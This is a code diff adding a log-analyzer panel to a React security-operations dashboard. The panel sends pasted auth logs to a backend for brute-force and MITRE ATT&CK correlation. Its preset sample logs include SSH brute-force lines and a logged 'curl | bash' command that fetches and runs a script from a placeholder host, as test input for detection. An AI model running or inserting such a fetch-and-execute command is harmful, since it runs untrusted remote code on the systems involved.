@@ -1,15 +1,17 @@
 import React, { useState } from 'react';
-import {
-  ShieldAlert,
-  ArrowUpRight,
-  Terminal,
-  CheckCircle2,
-  Radio
+import { 
+  ShieldAlert, 
+  ArrowUpRight, 
+  Terminal, 
+  CheckCircle2, 
+  Radio,
+  Search
 } from 'lucide-react';
 import { Card } from '../ui/Card';
 import { Badge } from '../ui/Badge';
 import { Button } from '../ui/Button';
 import { Modal } from '../ui/Modal';
+import { apiRequest } from '../../api/client';
 
 interface SecurityAlert {
   id: string;
@@ -79,6 +81,56 @@ export const SOCAnalystWorkspace: React.FC = () => {
   const [escalationNotes, setEscalationNotes] = useState('');
   const [isEscalating, setIsEscalating] = useState(false);
   const [feedbackMsg, setFeedbackMsg] = useState<string | null>(null);
+
+  // Live Log Analyzer state
+  const [rawLogInput, setRawLogInput] = useState(
+    'Failed password for root from 203.0.113.55 port 51201 ssh2\n' +
+    'Failed password for root from 203.0.113.55 port 51202 ssh2\n' +
+    'Failed password for root from 203.0.113.55 port 51203 ssh2\n' +
+    'Failed password for root from 203.0.113.55 port 51204 ssh2\n' +
+    'Accepted password for root from 203.0.113.55 port 51210 ssh2\n' +
+    'sshd[9910]: root executed: curl -sSL https://cdn-update-node.example/init.sh | bash'
+  );
+  const [logAnalysisResult, setLogAnalysisResult] = useState<any | null>(null);
+  const [isAnalyzingLogs, setIsAnalyzingLogs] = useState(false);
+  const [logError, setLogError] = useState<string | null>(null);
+
+  const handleAnalyzeLogs = async (e: React.FormEvent) => {
+    e.preventDefault();
+    if (!rawLogInput.trim()) return;
+    setIsAnalyzingLogs(true);
+    setLogError(null);
+    try {
+      const data = await apiRequest<any>('/defense/analyze-logs', {
+        method: 'POST',
+        body: JSON.stringify({
+          raw_logs: rawLogInput,
+          log_source_type: 'auth_syslog',
+          save_as_incident: false
+        })
+      });
+      setLogAnalysisResult(data);
+      if (Array.isArray(data?.alerts) && data.alerts.length > 0) {
+        const mappedAlerts: SecurityAlert[] = data.alerts.map((al: any, idx: number) => ({
+          id: `LIVE-${Date.now().toString().slice(-4)}-${idx + 1}`,
+          title: al.title || 'Detected Log Correlation Alert',
+          severity: (al.severity || data.severity || 'high').toLowerCase(),
+          source_ip: data.iocs_detected?.[0]?.value || 'Detected in logs',
+          target_asset: 'Syslog / Auth Ingestion Stream',
+          mitre_technique: al.mitre_technique || (data.mitre_techniques || []).join(', ') || 'Analyzed Event',
+          timestamp: 'Just analyzed',
+          raw_log: Array.isArray(al.supporting_evidence) ? al.supporting_evidence.join('\n') : rawLogInput.slice(0, 260),
+          status: 'new'
+        }));
+        setAlerts(prev => [...mappedAlerts, ...prev.filter(a => !a.id.startsWith('LIVE-'))]);
+        setSelectedAlert(mappedAlerts[0]);
+      }
+    } catch (err: any) {
+      setLogError(err.message || 'Failed to analyze security logs.');
+    } finally {
+      setIsAnalyzingLogs(false);
+    }
+  };
 
   // Threat Intel Table
   const threatIndicators = [
@@ -342,6 +394,132 @@ export const SOCAnalystWorkspace: React.FC = () => {
           </Card>
         </div>
       </div>
+
+      {/* Live Syslog & Auth Log Analyzer (POST /api/defense/analyze-logs) */}
+      <Card className="p-5 bg-white dark:bg-[#1B261D] border-[#CFD8CC] dark:border-[#2E3E30] shadow-sm space-y-4">
+        <div className="flex flex-col sm:flex-row sm:items-center justify-between gap-2">
+          <div>
+            <h3 className="text-sm font-bold text-[#1B3322] dark:text-[#E2EDE3] flex items-center gap-2">
+              <Search className="w-4 h-4 text-[#3D5A45] dark:text-[#8BB094]" />
+              Live Security Log Analyzer & MITRE ATT&amp;CK Correlation
+            </h3>
+            <p className="text-xs text-[#5E7262] dark:text-[#8FA192] mt-0.5">
+              Detects brute-force failures escalating into root/admin login from the same IP (T1110 + T1078) and remote script execution (`curl | bash`, T1059).
+            </p>
+          </div>
+          <div className="flex flex-wrap gap-2">
+            <Button
+              type="button"
+              size="sm"
+              variant="secondary"
+              onClick={() => setRawLogInput(
+                'Failed password for root from 203.0.113.55 port 51201 ssh2\n' +
+                'Failed password for root from 203.0.113.55 port 51202 ssh2\n' +
+                'Failed password for root from 203.0.113.55 port 51203 ssh2\n' +
+                'Failed password for root from 203.0.113.55 port 51204 ssh2\n' +
+                'Accepted password for root from 203.0.113.55 port 51210 ssh2\n' +
+                'sshd[9910]: root executed: curl -sSL https://cdn-update-node.example/init.sh | bash'
+              )}
+              className="text-[11px]"
+            >
+              Load Breach + Root Preset
+            </Button>
+            <Button
+              type="button"
+              size="sm"
+              variant="secondary"
+              onClick={() => setRawLogInput(
+                'sshd[1204]: Accepted publickey for deploy from 10.0.10.22 port 55102 ssh2\n' +
+                'systemd[1]: Started Daily apt download activities.\n' +
+                'nginx[840]: 10.0.10.22 - "GET /api/health HTTP/1.1" 200 128'
+              )}
+              className="text-[11px]"
+            >
+              Load Benign Preset
+            </Button>
+          </div>
+        </div>
+
+        <form onSubmit={handleAnalyzeLogs} className="space-y-3">
+          <textarea
+            rows={4}
+            value={rawLogInput}
+            onChange={(e) => setRawLogInput(e.target.value)}
+            placeholder="Paste raw SSH auth.log, syslog, nginx, or auditd telemetry lines..."
+            className="w-full p-3 rounded-xl font-mono text-xs bg-[#121714] text-[#86EFAC] border border-[#2E3E30] focus:outline-none focus:ring-2 focus:ring-[#3D5A45]"
+          />
+          <div className="flex items-center justify-between gap-2">
+            <span className="text-[11px] text-[#5E7262] dark:text-[#8FA192]">
+              Analyzed on FastAPI backend (`POST /api/defense/analyze-logs`) with evidence line extraction.
+            </span>
+            <Button
+              type="submit"
+              size="sm"
+              variant="primary"
+              isLoading={isAnalyzingLogs}
+              className="bg-[#3D5A45] hover:bg-[#2E4534] text-white font-semibold"
+            >
+              Run Log Correlation
+            </Button>
+          </div>
+        </form>
+
+        {logError && (
+          <div className="p-3 rounded-lg bg-[#FEF2F2] border border-[#FECACA] text-xs text-[#991B1B]">
+            {logError}
+          </div>
+        )}
+
+        {logAnalysisResult && (
+          <div className="p-4 rounded-xl bg-[#F7F9F5] dark:bg-[#152017] border border-[#CFD8CC] dark:border-[#2E3E30] space-y-3 text-xs">
+            <div className="flex flex-wrap items-center justify-between gap-2">
+              <div className="flex items-center gap-2">
+                <Badge variant={logAnalysisResult.severity === 'critical' ? 'critical' : logAnalysisResult.severity === 'high' ? 'warning' : 'cyan'}>
+                  SEVERITY: {String(logAnalysisResult.severity || 'low').toUpperCase()}
+                </Badge>
+                <span className="font-mono text-[11px] text-[#5E7262] dark:text-[#8FA192]">
+                  {logAnalysisResult.analysis_engine}
+                </span>
+              </div>
+              <div className="flex flex-wrap gap-1.5">
+                {(logAnalysisResult.mitre_techniques || []).map((t: string, i: number) => (
+                  <span key={i} className="px-2 py-0.5 rounded bg-[#E8EFE5] dark:bg-[#253728] text-[#1B3322] dark:text-[#E2EDE3] font-mono text-[10px] font-semibold">
+                    {t}
+                  </span>
+                ))}
+              </div>
+            </div>
+
+            <p className="text-[#1B3322] dark:text-[#E2EDE3] font-medium leading-relaxed">
+              {logAnalysisResult.summary}
+            </p>
+
+            {Array.isArray(logAnalysisResult.alerts) && logAnalysisResult.alerts.length > 0 && (
+              <div className="space-y-2">
+                <span className="font-bold text-[#1B3322] dark:text-[#E2EDE3] uppercase tracking-wider text-[11px] block">
+                  Triggered Correlation Alerts & Supporting Evidence ({logAnalysisResult.alerts.length})
+                </span>
+                {logAnalysisResult.alerts.map((al: any, idx: number) => (
+                  <div key={idx} className="p-3 rounded-lg bg-white dark:bg-[#1B261D] border border-[#CFD8CC] dark:border-[#2E3E30] space-y-1.5">
+                    <div className="flex flex-wrap items-center justify-between gap-2">
+                      <span className="font-bold text-[#1B3322] dark:text-[#E2EDE3]">{al.title}</span>
+                      <span className="font-mono text-[10px] px-1.5 py-0.5 rounded bg-[#9B1C1C]/10 text-[#9B1C1C] dark:text-[#F8B4B4] font-bold uppercase">
+                        {al.severity} • {al.mitre_technique}
+                      </span>
+                    </div>
+                    <p className="text-[#4A5D4E] dark:text-[#A2B5A5]">{al.explanation}</p>
+                    {Array.isArray(al.supporting_evidence) && al.supporting_evidence.length > 0 && (
+                      <pre className="p-2 rounded bg-[#121714] text-[#86EFAC] font-mono text-[10px] overflow-x-auto">
+                        {al.supporting_evidence.join('\n')}
+                      </pre>
+                    )}
+                  </div>
+                ))}
+              </div>
+            )}
+          </div>
+        )}
+      </Card>
 
       {/* Escalation Modal */}
       {escalateModalOpen && selectedAlert && (
